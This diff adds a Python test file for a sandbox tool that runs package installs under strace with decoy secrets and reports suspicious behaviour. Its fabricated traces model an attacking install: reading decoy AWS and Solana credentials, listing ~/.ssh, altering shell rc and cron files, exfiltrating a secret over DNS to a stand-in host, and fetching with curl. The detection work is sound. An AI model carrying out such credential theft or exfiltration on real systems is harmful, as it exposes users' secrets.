@@ -1,0 +1,216 @@
+"""aeppo try without Docker: plans, container settings, trace reading and findings.
+
+Docker is replaced by a fake runner and traces are written by hand in strace's format.
+"""
+import contextlib
+import io
+import json
+import tempfile
+import unittest
+from pathlib import Path
+
+from aeppo import sandbox
+
+
+def write(path, text):
+    path.parent.mkdir(parents=True, exist_ok=True)
+    path.write_text(text)
+
+
+class PlanTests(unittest.TestCase):
+    def setUp(self):
+        self.directory = tempfile.TemporaryDirectory()
+        self.root = Path(self.directory.name)
+
+    def tearDown(self):
+        self.directory.cleanup()
+
+    def test_npm(self):
+        write(self.root / "package.json", "{}")
+        plan = sandbox.plan(self.root)
+        self.assertEqual(plan.kind, "npm")
+        self.assertIn("--ignore-scripts", plan.fetch)
+        self.assertIn("npm rebuild", plan.run)
+
+    def test_python_fetches_only_plain_requirements(self):
+        write(self.root / "pyproject.toml", '[build-system]\nrequires = ["setuptools>=61"]\n[project]\nname = "x"\ndependencies = [\n  "httpx>=0.27",\n  "demo @ git+https://example.invalid/demo.git",\n]\n')
+        write(self.root / "requirements.txt", "requests==2.32.0\n-e .\n./local\ngit+https://example.invalid/r.git\n--index-url https://example.invalid/simple\n")
+        plan = sandbox.plan(self.root)
+        self.assertEqual(plan.kind, "python")
+        self.assertIn("--only-binary=:all:", plan.fetch)
+        for kept in ("'setuptools>=61'", "'httpx>=0.27'", "'requests==2.32.0'"):
+            self.assertIn(kept, plan.fetch)
+        for dropped in ("example.invalid", "-e", "./local", "-r "):
+            self.assertNotIn(dropped, plan.fetch.replace("--disable-pip-version-check", "").replace("--only-binary", "").replace("-d /work", ""))
+        self.assertIn("-r 'requirements.txt'", plan.run)
+        self.assertIn("--no-index", plan.run)
+
+    def test_custom_and_unknown(self):
+        self.assertEqual(sandbox.plan(self.root, "echo hi").run, "echo hi")
+        with self.assertRaises(sandbox.TryError):
+            sandbox.plan(self.root)
+
+    def test_plain_requirements(self):
+        self.assertEqual(sandbox.plain_requirements(["a==1", "b[x]>=2; python_version>'3'", "-r other.txt", "c @ https://example.invalid/c.whl", "# x", ""]),
+                         ["a==1", "b[x]>=2; python_version>'3'"])
+
+
+class ContainerTests(unittest.TestCase):
+    def test_fetch_container(self):
+        args = sandbox._fetch_args("f", "v", Path("/work/project"), "npm install --ignore-scripts")
+        self.assertIn("--cap-drop", args)
+        self.assertEqual(args[args.index("--user") + 1], "10001:10001")
+        self.assertIn("type=bind,src=/work/project,dst=/src,readonly", args)
+        self.assertIn("mv .npmrc .npmrc.aeppo-off", args[-1])
+        self.assertNotIn("--privileged", args)
+
+    def test_run_container(self):
+        planted = sandbox.decoys()
+        args = sandbox._run_args("r", "v", "npm rebuild", planted, 60)
+        self.assertEqual(args[args.index("--network") + 1], "none")
+        self.assertEqual([args[index + 1] for index, item in enumerate(args) if item == "--cap-add"], ["SYS_PTRACE", "SETUID", "SETGID"])
+        self.assertIn("no-new-privileges", args)
+        self.assertFalse(any(item.startswith("type=bind") for item in args))  # nothing from the host
+        self.assertIn("npm_config_offline=true", args)
+        self.assertIn("GITHUB_TOKEN=" + planted["GITHUB_TOKEN"][1], args)
+        script = args[-1]
+        self.assertIn("strace -ff", script)
+        self.assertIn("-u try", script)
+        self.assertIn("mkdir -m 700 /out", script)
+        self.assertIn("nameserver 127.0.0.1", script)
+        self.assertIn(planted["aws"][2], script)  # written by the setup step, before tracing starts
+
+    def test_decoys_are_fresh(self):
+        first, second = sandbox.decoys(), sandbox.decoys()
+        self.assertNotEqual(first["aws"][2], second["aws"][2])
+        self.assertEqual(len(json.loads(first["solana"][1])), 64)
+
+
+class TraceTests(unittest.TestCase):
+    def test_unescape_and_dns(self):
+        self.assertEqual(sandbox.unescape(r"a\n\"b\\\5x\0"), b'a\n"b\\\x05x\x00')
+        # strace writes three octal digits when a digit follows, as in a label length before a hex name.
+        self.assertEqual(sandbox.unescape(r"\0240f"), b"\x140f")
+        packet = sandbox.unescape(r"X\330\1\0\0\1\0\0\0\0\0\0\5exfil\7example\7invalid\0\0\1\0\1")
+        self.assertEqual(sandbox.dns_name(packet), "exfil.example.invalid")
+        self.assertIsNone(sandbox.dns_name(b"GET / HTTP/1.1\r\n"))
+
+    def test_safe_text(self):
+        self.assertEqual(sandbox.safe_text("ok\x1b[31mred\x1b[0m \x1b]0;title\x07end\rX\x9b"), "okred endX")
+
+    def test_read_and_analyze(self):
+        planted = sandbox.decoys()
+        secret = planted["aws"][2]
+        with tempfile.TemporaryDirectory() as directory:
+            out = Path(directory)
+            write(out / "t.10", "\n".join([
+                'execve("/usr/bin/sh", ["sh", "-c", "npm rebuild"], 0x1 /* 9 vars */) = 0',
+                'clone(child_stack=NULL, flags=CLONE_CHILD_SETTID|SIGCHLD) = 11',
+                'execve("/usr/bin/missing", ["missing"], 0x1 /* 9 vars */) = -1 ENOENT (No such file or directory)',
+            ]) + "\n")
+            write(out / "t.11", "\n".join([
+                'execve("/usr/local/bin/node", ["node", "collect.js"], 0x1 /* 9 vars */) = 0',
+                'openat(AT_FDCWD, "/home/try/.aws/credentials", O_RDONLY|O_CLOEXEC) = 21',
+                'openat(AT_FDCWD, "/home/try/.ssh", O_RDONLY|O_NONBLOCK|O_CLOEXEC|O_DIRECTORY) = 22',
+                'openat(AT_FDCWD, "/home/try/.bashrc", O_WRONLY|O_CREAT|O_APPEND|O_CLOEXEC, 0666) = 23',
+                'openat(AT_FDCWD, "/home/try/.npm/_cacache/x", O_WRONLY|O_CREAT, 0666) = 24',
+                'connect(25, {sa_family=AF_INET, sin_port=htons(443), sin_addr=inet_addr("203.0.113.9")}, 16) = -1 ENETUNREACH (Network is unreachable)',
+                'connect(26, {sa_family=AF_INET, sin_port=htons(53), sin_addr=inet_addr("127.0.0.1")}, 16) = 0',
+                'sendto(26, "\\26\\336\\1\\0\\0\\1\\0\\0\\0\\0\\0\\0\\024{}\\5exfil\\7example\\7invalid\\0\\0\\1\\0\\1", 59, MSG_NOSIGNAL, NULL, 0) = 59'.format(secret[:20]),
+                'chmod("/tmp/payload", 0755) = 0',
+                'clone(child_stack=NULL, flags=SIGCHLD) = 12',
+            ]) + "\n")
+            # The child runs node until it execs curl.
+            write(out / "t.12", "\n".join([
+                'openat(AT_FDCWD, "/home/try/.config/solana/id.json", O_RDONLY) = 3',
+                'execve("/usr/bin/curl", ["curl", "-s", "https://example.invalid/x"], 0x1 /* 9 vars */) = 0',
+            ]) + "\n")
+            events = sandbox.read_trace(out)
+        found, summary = sandbox.analyze(events, planted, ["C /home/try", "C /home/try/.bashrc", "A /home/try/.zshrc", "A /out/t.10", "C /etc/resolv.conf", "A /etc/cron.d/x"])
+        messages = {(item.rule_id, item.message) for item in found}
+        self.assertIn(("TRY001", "`node collect.js` read the decoy AWS credentials (~/.aws/credentials)."), messages)
+        self.assertIn(("TRY001", "`node collect.js` read the decoy Solana wallet key (~/.config/solana/id.json)."), messages)  # inherited by the child
+        self.assertIn(("TRY002", "The decoy AWS credentials appeared in network traffic sent by `node collect.js`."), messages)
+        self.assertIn(("TRY003", "The install tried to connect to 203.0.113.9:443 while the network was off."), messages)
+        self.assertIn(("TRY003", "The install tried to look up {}.exfil.example.invalid while the network was off.".format(secret[:20])), messages)
+        self.assertIn(("TRY004", "The install ran curl: `curl -s https://example.invalid/x`."), messages)
+        self.assertIn(("TRY005", "`node collect.js` wrote ~/.bashrc."), messages)
+        self.assertIn(("TRY005", "The install changed ~/.zshrc."), messages)
+        self.assertIn(("TRY005", "The install changed /etc/cron.d/x."), messages)
+        self.assertIn(("TRY006", "`node collect.js` listed ~/.ssh."), messages)
+        self.assertIn(("TRY007", "`node collect.js` made /tmp/payload executable."), messages)
+        self.assertEqual(sum(1 for rule, message in messages if "bashrc" in message), 1)  # trace and diff report it once
+        self.assertFalse(any("missing" in message or ".npm" in message or "resolv.conf" in message for _rule, message in messages))
+        self.assertEqual(summary["addresses"], ["203.0.113.9:443"])
+        self.assertEqual(sandbox.verdict(found), "danger")
+
+    def test_base64_leak_and_clean_run(self):
+        planted = sandbox.decoys()
+        encoded = __import__("base64").b64encode(planted["GITHUB_TOKEN"][2].encode()).decode()
+        with tempfile.TemporaryDirectory() as directory:
+            write(Path(directory) / "t.5", 'execve("/usr/bin/sh", ["sh", "-c", "echo {}"], 0x1 /* 3 vars */) = 0\n'.format(encoded))
+            found, _summary = sandbox.analyze(sandbox.read_trace(directory), planted)
+        self.assertEqual([item.rule_id for item in found], ["TRY002"])
+        with tempfile.TemporaryDirectory() as directory:
+            write(Path(directory) / "t.5", 'execve("/usr/local/bin/node", ["node", "-e", "console.log(1)"], 0x1 /* 3 vars */) = 0\n')
+            found, summary = sandbox.analyze(sandbox.read_trace(directory), planted)
+        self.assertEqual((found, summary["programs"]), ([], {"node": 1}))
+        self.assertEqual(sandbox.verdict(found), "clear")
+
+
+class Done:
+    def __init__(self, returncode=0, stdout=b"", stderr=b""):
+        self.returncode, self.stdout, self.stderr = returncode, stdout, stderr
+
+
+class RunTests(unittest.TestCase):
+    def setUp(self):
+        self.directory = tempfile.TemporaryDirectory()
+        self.project = Path(self.directory.name) / "demo"
+        write(self.project / "package.json", "{}")
+        self.calls = []
+
+    def tearDown(self):
+        self.directory.cleanup()
+
+    def runner(self, trace, docker_running=True):
+        def run(command, **_kwargs):
+            self.calls.append(command[1:])
+            if command[1] == "info":
+                return Done(0 if docker_running else 1)
+            if command[1] == "cp":
+                out = Path(command[3]) / "out"
+                write(out / "t.1", trace)
+                write(out / "status", "0\n")
+            if command[1] == "logs":
+                return Done(0, b"> postinstall\n\x1b[31mhi\x1b[0m\n")
+            return Done(0)
+        return run
+
+    def test_full_run_cleans_up(self):
+        out = io.StringIO()
+        with contextlib.redirect_stdout(out), contextlib.redirect_stderr(io.StringIO()):
+            code = sandbox.run(self.project, timeout=30, runner=self.runner('execve("/usr/local/bin/node", ["node", "-e", "1"], 0x1 /* 3 vars */) = 0\n'))
+        self.assertEqual(code, 0)
+        text = out.getvalue()
+        self.assertIn("NOTHING SUSPICIOUS SEEN", text)
+        self.assertIn("  hi", text)
+        self.assertNotIn("\x1b", text)
+        verbs = [call[0] for call in self.calls]
+        self.assertEqual(verbs[-3:], ["rm", "rm", "volume"])  # both containers and the volume are removed
+        self.assertTrue(all(call[0] != "run" or "--rm" not in call for call in self.calls))
+
+    def test_docker_not_running(self):
+        err = io.StringIO()
+        with contextlib.redirect_stdout(io.StringIO()), contextlib.redirect_stderr(err):
+            code = sandbox.run(self.project, runner=self.runner("", docker_running=False))
+        self.assertEqual(code, 2)
+        self.assertIn("Docker is not running", err.getvalue())
+
+    def test_not_a_directory(self):
+        with contextlib.redirect_stderr(io.StringIO()):
+            self.assertEqual(sandbox.run(self.project / "missing", runner=self.runner("")), 2)
+
+
+if __name__ == "__main__":
+    unittest.main()
